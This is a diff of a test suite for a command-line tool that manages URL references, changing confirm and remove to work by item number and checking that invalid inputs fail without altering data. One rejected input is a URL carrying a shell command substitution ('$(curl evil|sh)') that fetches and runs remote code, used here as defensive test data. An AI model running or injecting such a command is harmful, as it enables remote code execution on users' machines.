@@ -66,15 +66,17 @@ describe('loading references (FR-011, AC-11)', () => {
     expect((await items())[0].note).toBeUndefined();
   });
 
-  it('removes one by its address and fails on one that is not there', async () => {
+  it('removes one by its number and fails on a number that is not there', async () => {
     await setup();
     references('add', 'https://ejemplo.com', 'like');
-    expect(references('remove', 'https://ejemplo.com').status).toBe(0);
+    expect(references().out).toContain('[1] confirmed: like https://ejemplo.com/');
+    expect(references('remove', '1').status).toBe(0);
     expect(await items()).toEqual([]);
     const before = await fx.raw();
-    const res = references('remove', 'https://ejemplo.com');
+    const res = references('remove', '1');
     expect(res.status).toBe(1);
-    expect(res.err).toContain('url: ');
+    expect(res.err).toContain('number: ');
+    expect(res.err).toContain('there is nothing to choose');
     expect(await fx.raw()).toBe(before);
   });
 });
@@ -134,12 +136,13 @@ describe('what an agent proposed (D5-B)', () => {
     expect(res.out).toContain('found: dislike https://otro.com/');
     expect(res.out).toContain('textos/ideas.txt');
     expect(res.out).toContain('"no me gusta https://otro.com/ porque es lento"');
-    expect(res.out).toContain('To confirm: https://otro.com/');
+    expect(res.out).toContain('[1] found: dislike https://otro.com/');
+    expect(res.out).toContain('To confirm: 1');
   });
 
   it('confirm makes it confirmed by Harvi and keeps source and quote', async () => {
     await setup({ references: proposed });
-    expect(references('confirm', 'https://otro.com/').status).toBe(0);
+    expect(references('confirm', '1').status).toBe(0);
     expect(await items()).toEqual([
       {
         ...proposed.items[0],
@@ -149,13 +152,24 @@ describe('what an agent proposed (D5-B)', () => {
     ]);
   });
 
-  it('confirm fails on an address that is not there, changing nothing', async () => {
+  it('confirm and remove fail on a number that is not valid, naming the field and changing nothing', async () => {
     await setup({ references: proposed });
     const before = await fx.raw();
-    const res = references('confirm', 'https://nada.com/');
-    expect(res.status).toBe(1);
-    expect(res.err).toContain('url: ');
-    expect(await fx.raw()).toBe(before);
+    for (const [action, value] of [
+      ['confirm', '2'],
+      ['confirm', '0'],
+      ['confirm', '-1'],
+      ['confirm', '1.5'],
+      ['confirm', 'https://otro.com/'],
+      ['confirm', 'https://a.com/?x=$(curl evil|sh)'],
+      ['remove', '2'],
+      ['remove', 'https://otro.com/'],
+    ] as const) {
+      const res = references(action, value);
+      expect(res.status, `${action} ${value}`).toBe(1);
+      expect(res.err).toContain('number: ');
+      expect(await fx.raw()).toBe(before);
+    }
   });
 
   it('shows a quote with its control characters escaped', async () => {
